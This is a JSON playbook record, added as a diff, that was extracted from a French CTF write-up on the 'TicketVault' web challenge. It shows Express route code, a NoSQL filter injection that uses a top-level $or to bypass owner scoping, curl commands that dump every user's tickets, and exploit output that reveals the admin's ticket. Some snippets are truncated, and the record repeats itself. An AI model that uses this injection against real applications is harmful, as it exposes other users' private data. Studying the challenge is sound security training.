@@ -1,0 +1,302 @@
+{
+  "id": "dazbot13-boopt-ctf-writeups-4669daf7293a",
+  "technique_id": "TECH-60D9E6F88FE41E45",
+  "name": "TicketVault — injection de filtre NoSQL → broken access control",
+  "category": "web",
+  "schema_category": "web",
+  "subcategory": "nosql_injection",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "mongodb"
+  ],
+  "technologies": [
+    "Node.js",
+    "Express",
+    "Python"
+  ],
+  "description": "Chaque utilisateur s'enregistre, se connecte, crée des tickets (sujet / contenu) et ne doit voir que ses propres tickets. L'indice précise que l'admin possède un ticket contenant le flag et pointe vers la route de récupération des tickets et la logique de contrôle d'accès.",
+  "concept": "Chaque utilisateur s'enregistre, se connecte, crée des tickets (sujet / contenu) et ne doit voir que ses propres tickets. L'indice précise que l'admin possède un ticket contenant le flag et pointe vers la route de récupération des tickets et la logique de contrôle d'accès.",
+  "objective": "Reproduce the documented solution for TicketVault — injection de filtre NoSQL → broken access control and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Reconnaissance",
+    "Reconnaissance (command 2)",
+    "Vulnérabilité",
+    "Exploitation"
+  ],
+  "flag_method": {
+    "method": "The write-up states: Flag :** `<REDACTED_FLAG>` (voir règle de non-persistance des flags)",
+    "location": "solution text",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "DazBot13-boopt/ctf-writeups",
+    "url": "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/web/ticketvault.md",
+    "author": "DazBot13-boopt",
+    "license": "not stated",
+    "path": "web/ticketvault.md",
+    "commit": "71fa81a37e3725bc3e52100f0353e77d5884b185",
+    "retrieved_at": "2026-11-26T17:06:31.747860+00:00",
+    "content_sha256": "73631e819620b357c7e8a3ecc72fc32d4af2c2b24a3b6ae5e5c4abc76311797a",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "652302d3be1bbeaa26a1f14e9186990d917ae0ada032698f83b1e018557c57e8",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 5,
+          "kind": "bash",
+          "error": "bash: line 4: unexpected EOF while looking for matching `''"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/web/ticketvault.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/DazBot13-boopt/ctf-writeups/blob/71fa81a37e3725bc3e52100f0353e77d5884b185/web/ticketvault.md"
+  ],
+  "source_repository": "DazBot13-boopt/ctf-writeups",
+  "author": "DazBot13-boopt",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:06:31.747900+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "TicketVault — injection de filtre NoSQL → broken access control",
+      "idor",
+      "Unknown"
+    ],
+    "services": [
+      "http",
+      "mongodb"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "reconnaissance",
+      "phase": "recon",
+      "title": "Reconnaissance",
+      "action": "Dans server.js, deux routes se partagent l'affichage des tickets : /tickets fige { owner: req.session.username } → route sûre. /tickets/search délègue toute la construction du filtre à buildScopedFilter(req), qui est censé forcer owner == mais dont le code n'est pas fourni. La page /tickets révèle un champ « Advanced filter (JSON, power users) » lié au paramètre filter : Forme classique d'injection de filtre NoSQL : le serveur accepte un objet de requête MongoDB brut, contrôlé par le client, pui",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.get('/tickets', requireAuth, async (req, res) => {\n  const db = getDb();\n  const tickets = await db.collection('tickets')\n    .find({ owner: req.session.username }).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: '' });\n});\n\napp.get('/tickets/search', requireAuth, async (req, res) => {\n  const db = getDb();\n  const filter = buildScopedFilter(req);          // utils/ticketFilter.js (non fourni)\n  const tickets = await db.collection('tickets').find(filter).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: req.query.q || '' });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnérabilité",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "reconnaissance-command-2",
+      "phase": "recon",
+      "title": "Reconnaissance (command 2)",
+      "action": "Dans server.js, deux routes se partagent l'affichage des tickets : /tickets fige { owner: req.session.username } → route sûre. /tickets/search délègue toute la construction du filtre à buildScopedFilter(req), qui est censé forcer owner == mais dont le code n'est pas fourni. La page /tickets révèle un champ « Advanced filter (JSON, power users) » lié au paramètre filter : Forme classique d'injection de filtre NoSQL : le serveur accepte un objet de requête MongoDB brut, contrôlé par le client, pui\n\nDocumented artifact:\n\n  \n  \n    Advanced filter (JSON, power users)\n    \n  \n  Search",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "html",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnérabilité",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vuln-rabilit",
+      "phase": "analysis",
+      "title": "Vulnérabilité",
+      "action": "Comportement déterminé en boîte noire avec deux comptes de test, chacun possédant un ticket au nom distinctif : filter={\"owner\":\"\"} → sans effet : seul le ticket de l'appelant revient. Une clé owner de premier niveau fournie par l'attaquant est donc écrasée par le scope forcé (typiquement { ...parsedFilter, owner: session.username }). filter contenant un opérateur MongoDB de premier niveau ($or) → le scope saute : GET /tickets/search?filter={\"$or\":[{\"owner\":\"\"},{\"owner\":\"\"}]} renvoie les tickets\n\nDocumented artifact:\nGET /tickets/search?filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "1. Enregistrer un compte jetable (requireAuth ne vérifie que la présence de req.session.username, aucun privilège requis). 2. Appeler /tickets/search avec un filter dont la clause $or de premier niveau matche tous les documents. 3. Dans la réponse HTML, isoler le ticket dont owner vaut exactement admin. PoC automatisé (exploit.py, exécuté avec python3 -I) :",
+      "purpose": "",
+      "precondition": "",
+      "command": "# 1. Enregistrement\ncurl -s -c ck.txt -X POST http://:/register \\\n  -d \"username=exploit_user&password=<REDACTED_SECRET>\"\n\n# 2. Dump de tous les tickets via le bypass de scope $or\ncurl -s -G -b ck.txt \"http://:/tickets/search\" \\\n  --data-urlencode 'filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}' \\\n  -o alltickets.html\n\n# 3. Extraction du ticket de l'admin\ngrep -i -B2 -A2 'owner: admin<' alltickets.html",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Résultat",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "1. Enregistrer un compte jetable (requireAuth ne vérifie que la présence de req.session.username, aucun privilège requis). 2. Appeler /tickets/search avec un filter dont la clause $or de premier niveau matche tous les documents. 3. Dans la réponse HTML, isoler le ticket dont owner vaut exactement admin. PoC automatisé (exploit.py, exécuté avec python3 -I) :",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 -I exploit.py http://:\n[+] Registered/logged in as exploit_\n[+] GET /tickets/search?filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}\n[!] Ticket de l'admin :\n    subject: Root cause analysis - incident 2024-03\n    content: Postmortem notes ... Access recovery token: <REDACTED_SECRET>\n\n[FLAG] <REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Résultat",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "r-sultat",
+      "phase": "analysis",
+      "title": "Résultat",
+      "action": "Flag récupéré dans le ticket « Root cause analysis - incident 2024-03 » (owner: admin). Valeur réelle non persistée ici conformément à la règle de protection des flags :\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "reconnaissance",
+      "phase": "recon",
+      "title": "Reconnaissance",
+      "action": "Dans server.js, deux routes se partagent l'affichage des tickets : /tickets fige { owner: req.session.username } → route sûre. /tickets/search délègue toute la construction du filtre à buildScopedFilter(req), qui est censé forcer owner == mais dont le code n'est pas fourni. La page /tickets révèle un champ « Advanced filter (JSON, power users) » lié au paramètre filter : Forme classique d'injection de filtre NoSQL : le serveur accepte un objet de requête MongoDB brut, contrôlé par le client, pui",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "app.get('/tickets', requireAuth, async (req, res) => {\n  const db = getDb();\n  const tickets = await db.collection('tickets')\n    .find({ owner: req.session.username }).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: '' });\n});\n\napp.get('/tickets/search', requireAuth, async (req, res) => {\n  const db = getDb();\n  const filter = buildScopedFilter(req);          // utils/ticketFilter.js (non fourni)\n  const tickets = await db.collection('tickets').find(filter).toArray();\n  res.render('tickets', { tickets, username: req.session.username, q: req.query.q || '' });\n});",
+      "language": "js",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnérabilité",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "reconnaissance-command-2",
+      "phase": "recon",
+      "title": "Reconnaissance (command 2)",
+      "action": "Dans server.js, deux routes se partagent l'affichage des tickets : /tickets fige { owner: req.session.username } → route sûre. /tickets/search délègue toute la construction du filtre à buildScopedFilter(req), qui est censé forcer owner == mais dont le code n'est pas fourni. La page /tickets révèle un champ « Advanced filter (JSON, power users) » lié au paramètre filter : Forme classique d'injection de filtre NoSQL : le serveur accepte un objet de requête MongoDB brut, contrôlé par le client, pui\n\nDocumented artifact:\n\n  \n  \n    Advanced filter (JSON, power users)\n    \n  \n  Search",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "html",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnérabilité",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vuln-rabilit",
+      "phase": "analysis",
+      "title": "Vulnérabilité",
+      "action": "Comportement déterminé en boîte noire avec deux comptes de test, chacun possédant un ticket au nom distinctif : filter={\"owner\":\"\"} → sans effet : seul le ticket de l'appelant revient. Une clé owner de premier niveau fournie par l'attaquant est donc écrasée par le scope forcé (typiquement { ...parsedFilter, owner: session.username }). filter contenant un opérateur MongoDB de premier niveau ($or) → le scope saute : GET /tickets/search?filter={\"$or\":[{\"owner\":\"\"},{\"owner\":\"\"}]} renvoie les tickets\n\nDocumented artifact:\nGET /tickets/search?filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation",
+      "phase": "exploitation",
+      "title": "Exploitation",
+      "action": "1. Enregistrer un compte jetable (requireAuth ne vérifie que la présence de req.session.username, aucun privilège requis). 2. Appeler /tickets/search avec un filter dont la clause $or de premier niveau matche tous les documents. 3. Dans la réponse HTML, isoler le ticket dont owner vaut exactement admin. PoC automatisé (exploit.py, exécuté avec python3 -I) :",
+      "purpose": "",
+      "precondition": "",
+      "command": "# 1. Enregistrement\ncurl -s -c ck.txt -X POST http://:/register \\\n  -d \"username=exploit_user&password=<REDACTED_SECRET>\"\n\n# 2. Dump de tous les tickets via le bypass de scope $or\ncurl -s -G -b ck.txt \"http://:/tickets/search\" \\\n  --data-urlencode 'filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}' \\\n  -o alltickets.html\n\n# 3. Extraction du ticket de l'admin\ngrep -i -B2 -A2 'owner: admin<' alltickets.html",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Résultat",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-command-2",
+      "phase": "exploitation",
+      "title": "Exploitation (command 2)",
+      "action": "1. Enregistrer un compte jetable (requireAuth ne vérifie que la présence de req.session.username, aucun privilège requis). 2. Appeler /tickets/search avec un filter dont la clause $or de premier niveau matche tous les documents. 3. Dans la réponse HTML, isoler le ticket dont owner vaut exactement admin. PoC automatisé (exploit.py, exécuté avec python3 -I) :",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 -I exploit.py http://:\n[+] Registered/logged in as exploit_\n[+] GET /tickets/search?filter={\"$or\":[{\"owner\":{\"$exists\":true}}]}\n[!] Ticket de l'admin :\n    subject: Root cause analysis - incident 2024-03\n    content: Postmortem notes ... Access recovery token: <REDACTED_SECRET>\n\n[FLAG] <REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Résultat",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "r-sultat",
+      "phase": "analysis",
+      "title": "Résultat",
+      "action": "Flag récupéré dans le ticket « Root cause analysis - incident 2024-03 » (owner: admin). Valeur réelle non persistée ici conformément à la règle de protection des flags :\n\nDocumented artifact:\n<REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:06:32.513485+00:00",
+  "updated_at": "2026-11-27T16:41:21.924538+00:00"
+}
